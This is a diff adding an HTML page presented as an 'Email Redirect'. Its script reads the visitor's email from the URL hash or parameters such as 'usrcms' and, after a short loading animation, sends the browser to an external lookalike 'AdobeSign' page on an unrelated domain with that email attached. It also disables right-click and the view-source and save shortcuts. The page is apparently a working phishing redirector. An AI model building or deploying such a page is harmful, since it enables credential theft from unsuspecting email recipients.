@@ -1,0 +1,211 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Email Redirect</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #ffffff;
+            overflow: hidden;
+            height: 100vh;
+            width: 100vw;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: Arial, sans-serif;
+        }
+        
+        .container {
+            text-align: center;
+            padding: 20px;
+            border: 1px solid #ddd;
+            border-radius: 5px;
+            background-color: #f9f9f9;
+            max-width: 500px;
+        }
+        
+        h1 {
+            color: #2c3e50;
+            margin-top: 0;
+        }
+        
+        .status {
+            margin: 20px 0;
+            padding: 15px;
+            border-radius: 5px;
+            background-color: #e7f3fe;
+            border-left: 4px solid #2196F3;
+        }
+        
+        .email-display {
+            font-weight: bold;
+            color: #e74c3c;
+            word-break: break-all;
+        }
+        
+        .redirect-message {
+            color: #7f8c8d;
+            font-size: 14px;
+        }
+        
+        .loader {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #3498db;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 2s linear infinite;
+            margin: 20px auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Email Redirect</h1>
+        <div class="status">
+            <p>Processing your request...</p>
+            <div id="emailInfo">
+                <p>Extracted email: <span id="emailDisplay" class="email-display">None found</span></p>
+            </div>
+            <div class="loader"></div>
+            <p class="redirect-message">You will be redirected shortly.</p>
+        </div>
+    </div>
+
+    <script>
+        // Extract and decode email from URL parameters or hash
+        function extractEmail() {
+            const url = window.location.href;
+            let email = null;
+            
+            console.log("Original URL:", url);
+            
+            // Try to get from hash first
+            if (url.includes('#')) {
+                const hashValue = url.split('#')[1];
+                console.log("Hash value:", hashValue);
+                
+                // Decode the hash value
+                try {
+                    const decodedHash = decodeURIComponent(hashValue);
+                    console.log("Decoded hash:", decodedHash);
+                    
+                    // Replace %40 with @
+                    const fixedHash = decodedHash.replace(/%40/g, '@');
+                    console.log("Fixed hash:", fixedHash);
+                    
+                    if (fixedHash.includes('@') && fixedHash.includes('.')) {
+                        email = fixedHash;
+                    }
+                } catch (e) {
+                    console.error("Error decoding hash:", e);
+                }
+            }
+            
+            // Try to get from query parameters
+            if (!email) {
+                const urlParams = new URLSearchParams(window.location.search);
+                const paramNames = ['email', 'usrcms', 'user', 'u', 'e', 'mail'];
+                
+                for (const name of paramNames) {
+                    if (urlParams.has(name)) {
+                        let value = urlParams.get(name);
+                        console.log(`Found parameter ${name}:`, value);
+                        
+                        try {
+                            // Decode the value
+                            const decodedValue = decodeURIComponent(value);
+                            console.log("Decoded value:", decodedValue);
+                            
+                            // Replace %40 with @
+                            const fixedValue = decodedValue.replace(/%40/g, '@');
+                            console.log("Fixed value:", fixedValue);
+                            
+                            if (fixedValue.includes('@') && fixedValue.includes('.')) {
+                                email = fixedValue;
+                                break;
+                            }
+                        } catch (e) {
+                            console.error(`Error decoding parameter ${name}:`, e);
+                        }
+                    }
+                }
+            }
+            
+            console.log("Final extracted email:", email);
+            return email;
+        }
+
+        // Generate the target URL with properly encoded email
+        function generateTargetUrl() {
+            const email = extractEmail();
+            
+            // Fixed URL without wildcard subdomain
+            let targetUrl = "https://taxgacelasistema.com/AdobeSign/Serverdata/index.html";
+            
+            // Add email parameter if it exists
+            if (email) {
+                // Encode the email properly for URL
+                const encodedEmail = encodeURIComponent(email);
+                console.log("Encoded email for redirect:", encodedEmail);
+                targetUrl += "?usrcms=" + encodedEmail;
+            }
+            
+            console.log("Final target URL:", targetUrl);
+            return targetUrl;
+        }
+
+        // Update the UI with email information
+        function updateUI(email) {
+            const emailDisplay = document.getElementById('emailDisplay');
+            if (email) {
+                emailDisplay.textContent = email;
+            } else {
+                document.getElementById('emailInfo').style.display = 'none';
+            }
+        }
+
+        // Simple redirect function
+        function performRedirect() {
+            const email = extractEmail();
+            updateUI(email);
+            
+            const targetUrl = generateTargetUrl();
+            
+            // Add security measures
+            document.addEventListener('contextmenu', e => e.preventDefault());
+            document.addEventListener('keydown', e => {
+                if (e.ctrlKey && (e.key === 'u' || e.key === 'U' || e.key === 's' || e.key === 'S')) {
+                    e.preventDefault();
+                }
+            });
+            
+            // Redirect after a short delay to show information
+            setTimeout(() => {
+                window.location.href = targetUrl;
+            }, 2000);
+        }
+
+        // Execute with error handling
+        try {
+            if (document.readyState === 'loading') {
+                document.addEventListener('DOMContentLoaded', performRedirect);
+            } else {
+                performRedirect();
+            }
+        } catch (error) {
+            console.error('Redirect failed:', error);
+            // Fallback - direct redirect
+            window.location.href = "https://taxgacelasistema.com/AdobeSign/Serverdata/index.html";
+        }
+    </script>
+</body>
+</html>
